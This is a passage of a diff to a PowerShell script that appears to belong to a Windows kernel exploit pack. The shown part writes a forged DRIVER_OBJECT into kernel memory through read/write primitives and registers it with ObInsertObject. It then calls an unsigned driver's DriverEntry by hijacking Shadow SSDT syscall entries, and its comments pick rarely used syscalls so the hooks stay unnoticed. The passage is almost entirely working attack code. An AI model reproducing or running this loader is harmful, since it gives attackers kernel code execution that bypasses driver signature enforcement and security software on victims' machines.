+        Log ("  DriverObject at 0x{0:X} (status 0x{1:X})" -f $DrvObjVA, $St) 'OK'
+
+        # 6c: Build + write DRIVER_OBJECT
+        $State.Phase = 'PHASE6c_InitDriverObject'
+
+        $IopRVA = [Int64](Resolve-SymbolFromPdb -FunctionName IopInvalidDeviceRequest)
+        $IopVA  = [Int64]($KernelBase + $IopRVA)
+        Log ("  IopInvalidDeviceRequest = 0x{0:X}" -f $IopVA)
+
+        $DO = New-Object byte[] $DrvObjSize
+
+        $W8 = { param($Off, [Int64]$V)
+            [Array]::Copy([BitConverter]::GetBytes($V), 0, $DO, $Off, 8) }
+        $W4 = { param($Off, [Int32]$V)
+            [Array]::Copy([BitConverter]::GetBytes($V), 0, $DO, $Off, 4) }
+        $W2 = { param($Off, [Int16]$V)
+            [Array]::Copy([BitConverter]::GetBytes($V), 0, $DO, $Off, 2) }
+
+        & $W2 0x00 ([Int16]4)                                # Type = IO_TYPE_DRIVER
+        & $W2 0x02 ([Int16]$DrvObjSize)                      # Size
+        & $W8 0x18 ([Int64]$ExecBase)                        # DriverStart = exec VA
+        & $W4 0x20 ([Int32]$ImageSize)                       # DriverSize
+        & $W8 0x30 ([Int64]($DrvObjVA + 0x150))              # DriverExtension
+        & $W8 0x58 ([Int64]($ExecBase + $EntryRVA))          # DriverInit  = exec entry
+
+        for ($m = 0; $m -lt 28; $m++) {
+            & $W8 (0x70 + $m * 8) ([Int64]$IopVA)
+        }
+
+        & $W8 0x150 ([Int64]$DrvObjVA)                       # Extension.DriverObject = self
+
+        Log "  Writing DRIVER_OBJECT..."
+        Write-VirtualAddress -VA ([IntPtr]$DrvObjVA) -Value $DO | Out-Null
+        Log ("  DRIVER_OBJECT initialized: Start=0x{0:X} Size=0x{1:X} Init=0x{2:X}" -f `
+            $PoolBase, $ImageSize, [Int64]($PoolBase + $EntryRVA)) 'OK'
+
+        # 6d: ObInsertObject + ObMakeTemporaryObject
+        $State.Phase = 'PHASE6d_ObInsert'
+        Log "  ObInsertObject..."
+        Invoke-SsdtNtCallHijack -Function ObInsertObject `
+            -Values @($DrvObjVA, 0L, [Int64]0x1F01FF, 0L, 0L, 0L) | Out-Null
+
+        Log "  ObMakeTemporaryObject..."
+        Invoke-SsdtNtCallHijack -Function ObMakeTemporaryObject `
+            -Values @($DrvObjVA, 0L) | Out-Null
+
+        Log "PHASE 6 complete" 'OK'
+
+        # ==============================================================
+        # PHASE 7 -- Call DriverEntry via Shadow SSDT callback hijack
+        # ==============================================================
+
+        $State.Phase = 'PHASE7_DRIVER_ENTRY'
+        $RegPtr  = Init-NativeString -Value $RegistryPath -Encoding Unicode
+        $EntryVA = [Int64]($ExecBase + $EntryRVA)
+        $State.EntryVA = $EntryVA
+
+        Log ("PHASE 7: Calling DriverEntry at 0x{0:X}..." -f $EntryVA)
+        Log ("  Arg1 DriverObject = 0x{0:X}" -f $DrvObjVA)
+        Log ("  Arg2 RegistryPath = {0}" -f $RegistryPath)
+
+        # --- Shadow SSDT callback hijack (inline, 2-param) ---
+        $Ret = Invoke-KernelVA -TargetVA $EntryVA -Values @($DrvObjVA, $RegPtr.ToInt64()) -ReturnMode Int64
+        $StatusText = if ($Ret -eq 0) { 'STATUS_SUCCESS' } else { "0x{0:X}" -f $Ret }
+        Log ("DriverEntry returned: {0}" -f $StatusText) $(if ($Ret -eq 0) {'OK'} else {'WARN'})
+
+        # ==============================================================
+        # POST-ENTRY -- Clear DO_DEVICE_INITIALIZING on all devices
+        # IopLoadDriver does this after DriverEntry returns SUCCESS.
+        # Without it the I/O Manager rejects NtCreateFile with
+        # STATUS_NO_SUCH_DEVICE (0xC000000E).
+        # ==============================================================
+
+        if ($Ret -eq 0) {
+            $DevObj = Read-VirtualAddress -VA ([IntPtr]($DrvObjVA + 0x08)) -AsLong
+            $DevCount = 0
+            while ($DevObj -ne 0) {
+                $Flags    = Read-VirtualAddress -VA ([IntPtr]($DevObj + 0x30)) -AsInt
+                $NewFlags = $Flags -band (-bnot 0x80)   # clear DO_DEVICE_INITIALIZING (0x80)
+                if ($Flags -ne $NewFlags) {
+                    Write-VirtualAddress -VA ([IntPtr]($DevObj + 0x30)) -Int $NewFlags | Out-Null
+                    $DevCount++
+                    Log ("  Cleared DO_DEVICE_INITIALIZING on device 0x{0:X} (flags 0x{1:X} -> 0x{2:X})" -f $DevObj, $Flags, $NewFlags)
+                }
+                # Walk NextDevice chain (offset 0x10)
+                $DevObj = Read-VirtualAddress -VA ([IntPtr]($DevObj + 0x10)) -AsLong
+            }
+            Log ("  {0} device(s) unblocked" -f $DevCount) 'OK'
+        }
+
+        Log "============================================"
+        Log "MAPPING COMPLETE"
+        Log ("  DriverObject = 0x{0:X}" -f $DrvObjVA)
+        Log ("  ImageBase    = 0x{0:X}" -f $PoolBase)
+        Log ("  ImageSize    = 0x{0:X}" -f $ImageSize)
+        Log ("  EntryPoint   = 0x{0:X}" -f $EntryVA)
+        Log ("  NtStatus     = {0}" -f $StatusText)
+        Log ("  Imports      = {0} resolved" -f $ImportCount)
+        Log ("  Relocations  = {0} applied" -f $RelocCount)
+        Log ("  Log saved to : {0}" -f $LogPath)
+        Log "============================================" 'OK'
+
+        # ==============================================================
+        # POST-ENTRY -- Open device handle (inline Get-MappedDriverHandle)
+        # ==============================================================
+
+        $DevHandle = [IntPtr]::Zero
+        if ($Ret -eq 0 -and $DeviceName) {
+            $filePath = "\$DevicePrefix\$DeviceName"
+            Log ("  Opening handle to {0}..." -f $filePath)
+
+            $FileHandle       = [IntPtr]::Zero
+            $IoStatusBlock    = New-IntPtr -Size 16
+            $ObjectAttributes = New-IntPtr -Size 48 -WriteSizeAtZero
+            $ObjectName       = Init-NativeString -Encoding Unicode -Value $filePath
+            $Marshal::WriteIntPtr($ObjectAttributes, 0x10, $ObjectName)
+            $Marshal::WriteInt32($ObjectAttributes,  0x18, 0x40)
+
+            $hr = $NtApi::NtCreateFile(
+                ([ref]$FileHandle),
+                0xC0000000,
+                $ObjectAttributes,
+                $IoStatusBlock,
+                [IntPtr]::Zero,
+                0x00,
+                0x03,
+                0x01,
+                0x00,
+                [IntPtr]::Zero,
+                0x00
+            )
+
+            Free-IntPtr -handle $IoStatusBlock
+            Free-IntPtr -handle $ObjectAttributes
+            Free-NativeString -StringPtr $ObjectName
+
+            if ($hr -eq 0) {
+                $DevHandle = $FileHandle
+                Log ("  Handle = 0x{0:X}" -f $DevHandle.ToInt64()) 'OK'
+            } else {
+                $err = Parse-ErrorMessage -MessageId $hr -Flags NTSTATUS
+                Log ("  NtCreateFile failed: 0x{0:X8} {{{1}}}" -f $hr, $err) 'WARN'
+            }
+        }
+
+        [PSCustomObject]@{
+            DriverObject = $DrvObjVA
+            ImageBase    = $PoolBase
+            ImageSize    = $ImageSize
+            EntryPoint   = $EntryVA
+            NtStatus     = $Ret
+            Handle       = $DevHandle
+        }
+
+    } catch {
+        Log "============================================"
+        Log "CRASH / EXCEPTION" 'ERROR'
+        Log ("  Phase       : {0}" -f $State.Phase) 'ERROR'
+        Log ("  Error       : {0}" -f $_.Exception.Message) 'ERROR'
+        Log ("  PoolBase    : 0x{0:X}" -f $State.PoolBase) 'ERROR'
+        Log ("  DrvObjVA    : 0x{0:X}" -f $State.DrvObjVA) 'ERROR'
+        Log ("  ImageSize   : 0x{0:X}" -f $State.ImageSize) 'ERROR'
+        Log ("  EntryVA     : 0x{0:X}" -f $State.EntryVA) 'ERROR'
+        Log ("  LastImport  : {0}" -f $State.LastImport) 'ERROR'
+        Log ("  RelocCount  : {0}" -f $State.RelocCount) 'ERROR'
+        Log ("  ImportCount : {0}" -f $State.ImportCount) 'ERROR'
+        Log ("  ChunksWritten: {0}" -f $State.ChunksWritten) 'ERROR'
+        Log ("  ScriptStack : {0}" -f $_.ScriptStackTrace) 'ERROR'
+        Log "============================================"
+        Log ("Log saved to: {0}" -f $LogPath) 'ERROR'
+
+        throw
+    } finally {
+        $Pin.Free()
+    }
+}
 #endregion
 #region RVA
 # Demo
@@ -7638,19 +8502,19 @@ Function Invoke-SsdtCallbackHijack {
 
     $ParamCount = if ($Values -eq $null) { 0 } else { $Values.Length }
     switch ($ParamCount) {
-        0  { $Hook = "NtUserGetCaretBlinkTime"         }  # 0 params  — almost never queried
-        1  { $Hook = "NtGdiPathToRegion"               }  # 1 param   — legacy GDI, rare
-        2  { $Hook = "NtUserGetPriorityClipboardFormat"}  # 2 params  — legacy clipboard
-        3  { $Hook = "NtUserGetClipboardFormatName"    }  # 3 params  — rarely hit
-        4  { $Hook = "NtUserMapVirtualKeyEx"           }  # 4 params  — rarely direct-called
-        5  { $Hook = "NtUserGetMouseMovePointsEx"      }  # 5 params  — almost dead API
-        6  { $Hook = "NtGdiAngleArc"                   }  # 6 params  — legacy GDI
-        7  { $Hook = "NtUserToUnicodeEx"               }  # 7 params  — keep, quiet enough
-        8  { $Hook = "NtUserScrollWindowEx"            }  # 8 params  — rarely direct syscall
-        9  { $Hook = "NtGdiGetDIBitsInternal"          }  # 9 params  — rare direct call
-        10 { $Hook = "NtGdiArcInternal"                }  # 10 params — legacy GDI arc
-        11 { $Hook = "NtGdiPlgBlt"                     }  # 11 params — essentially dead
-        12 { $Hook = "NtGdiStretchBlt"                 }  # 12 params — nobody calls NtGdi directly
+        0  { $Hook = "NtUserGetCaretBlinkTime"         }  # 0 params  # almost never queried
+        1  { $Hook = "NtGdiPathToRegion"               }  # 1 param   # legacy GDI, rare
+        2  { $Hook = "NtUserGetPriorityClipboardFormat"}  # 2 params  # legacy clipboard
+        3  { $Hook = "NtUserGetClipboardFormatName"    }  # 3 params  # rarely hit
+        4  { $Hook = "NtUserMapVirtualKeyEx"           }  # 4 params  # rarely direct-called
+        5  { $Hook = "NtUserGetMouseMovePointsEx"      }  # 5 params  # almost dead API
+        6  { $Hook = "NtGdiAngleArc"                   }  # 6 params  # legacy GDI
+        7  { $Hook = "NtUserToUnicodeEx"               }  # 7 params  # keep, quiet enough
+        8  { $Hook = "NtUserScrollWindowEx"            }  # 8 params  # rarely direct syscall
+        9  { $Hook = "NtGdiGetDIBitsInternal"          }  # 9 params  # rare direct call
+        10 { $Hook = "NtGdiArcInternal"                }  # 10 params # legacy GDI arc
+        11 { $Hook = "NtGdiPlgBlt"                     }  # 11 params # essentially dead
+        12 { $Hook = "NtGdiStretchBlt"                 }  # 12 params # nobody calls NtGdi directly
     }
 
     $osBuild = [Marshal]::ReadInt32(0x7FFE0000, 0x260)
@@ -7754,19 +8618,19 @@ Function Invoke-SsdtShadowCallHijack {
 
     $ParamCount = if ($Values -eq $null) { 0 } else { $Values.Length }
     switch ($ParamCount) {
-        0  { $Hook = "NtUserGetCaretBlinkTime"         }  # 0 params  — almost never queried
-        1  { $Hook = "NtGdiPathToRegion"               }  # 1 param   — legacy GDI, rare
-        2  { $Hook = "NtUserGetPriorityClipboardFormat"}  # 2 params  — legacy clipboard
-        3  { $Hook = "NtUserGetClipboardFormatName"    }  # 3 params  — rarely hit
-        4  { $Hook = "NtUserMapVirtualKeyEx"           }  # 4 params  — rarely direct-called
-        5  { $Hook = "NtUserGetMouseMovePointsEx"      }  # 5 params  — almost dead API
-        6  { $Hook = "NtGdiAngleArc"                   }  # 6 params  — legacy GDI
-        7  { $Hook = "NtUserToUnicodeEx"               }  # 7 params  — keep, quiet enough
-        8  { $Hook = "NtUserScrollWindowEx"            }  # 8 params  — rarely direct syscall
-        9  { $Hook = "NtGdiGetDIBitsInternal"          }  # 9 params  — rare direct call
-        10 { $Hook = "NtGdiArcInternal"                }  # 10 params — legacy GDI arc
-        11 { $Hook = "NtGdiPlgBlt"                     }  # 11 params — essentially dead
-        12 { $Hook = "NtGdiStretchBlt"                 }  # 12 params — nobody calls NtGdi directly
+        0  { $Hook = "NtUserGetCaretBlinkTime"         }  # 0 params  # almost never queried
+        1  { $Hook = "NtGdiPathToRegion"               }  # 1 param   # legacy GDI, rare
+        2  { $Hook = "NtUserGetPriorityClipboardFormat"}  # 2 params  # legacy clipboard
+        3  { $Hook = "NtUserGetClipboardFormatName"    }  # 3 params  # rarely hit
+        4  { $Hook = "NtUserMapVirtualKeyEx"           }  # 4 params  # rarely direct-called
+        5  { $Hook = "NtUserGetMouseMovePointsEx"      }  # 5 params  # almost dead API
+        6  { $Hook = "NtGdiAngleArc"                   }  # 6 params  # legacy GDI
+        7  { $Hook = "NtUserToUnicodeEx"               }  # 7 params  # keep, quiet enough
+        8  { $Hook = "NtUserScrollWindowEx"            }  # 8 params  # rarely direct syscall
+        9  { $Hook = "NtGdiGetDIBitsInternal"          }  # 9 params  # rare direct call
+        10 { $Hook = "NtGdiArcInternal"                }  # 10 params # legacy GDI arc
+        11 { $Hook = "NtGdiPlgBlt"                     }  # 11 params # essentially dead
+        12 { $Hook = "NtGdiStretchBlt"                 }  # 12 params # nobody calls NtGdi directly
     }
 
     # Shadow SSDT Hijacking- Achieving Kernel Code Execution via Read-Write Exploit Pack
